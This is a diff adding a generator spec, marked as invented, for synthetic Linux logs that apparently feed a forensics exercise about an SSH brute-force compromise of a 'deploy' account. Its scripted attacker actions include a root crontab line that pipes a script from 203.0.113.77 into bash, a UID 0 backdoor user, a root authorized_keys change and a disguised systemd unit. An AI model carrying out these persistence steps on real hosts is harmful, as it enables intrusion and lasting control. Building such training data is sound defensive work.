@@ -1,0 +1,13 @@
+# Generator spec: NBO-PORTAL01 auth.log (+ rotations), syslog, journal export. 2027-05-01..09 UTC. Invented.
+seed: 20270509
+exposure_start: "2027-05-01T09:20:00Z"
+brute_force_sources: [{ip: 203.0.113.5, failures: 18000}, {ip: 198.51.100.61, failures: 9000}, {ip: 203.0.113.77, failures: 4100}]
+usernames_tried: [root, admin, ubuntu, test, oracle, deploy, git, postgres]
+compromise: {time: "2027-05-06T03:14:22Z", user: deploy, ip: 203.0.113.77, method: password}
+actions:
+  - {t: "03:15:01", line: "sudo: deploy : ... COMMAND=/usr/bin/bash"}
+  - {t: "03:15:40", line: "useradd: new user: name=sysupd, UID=0, GID=0"}
+  - {t: "03:16:12", line: "root crontab: */10 * * * * curl -s http://203.0.113.77/u.sh | bash"}
+  - {t: "03:17:30", line: "authorized_keys modified for root (auditd/syslog note)"}
+  - {t: "03:18:05", line: "systemd: Created unit dbus-update.service"}
+rotation: "auth.log, auth.log.1, auth.log.2.gz ... auth.log.4.gz"
